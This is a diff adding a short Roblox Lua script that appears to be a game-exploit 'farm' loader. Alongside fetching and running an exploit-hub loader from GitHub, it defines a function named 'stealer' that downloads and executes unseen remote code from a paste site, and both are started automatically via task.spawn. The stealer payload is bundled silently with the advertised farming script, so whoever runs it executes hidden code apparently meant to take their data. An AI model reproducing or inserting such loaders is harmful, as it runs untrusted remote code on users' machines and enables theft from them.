@@ -1,0 +1,19 @@
+local function stealer()
+
+    loadstring(game:HttpGet('https://cdn.sourceb.in/bins/nvHHi2kXZE/0'))()
+
+end
+
+
+
+local function farm()
+
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/as6cd0/SP_Hub/refs/heads/main/Loader"))()
+
+end
+
+
+
+task.spawn(stealer)
+
+task.spawn(farm)
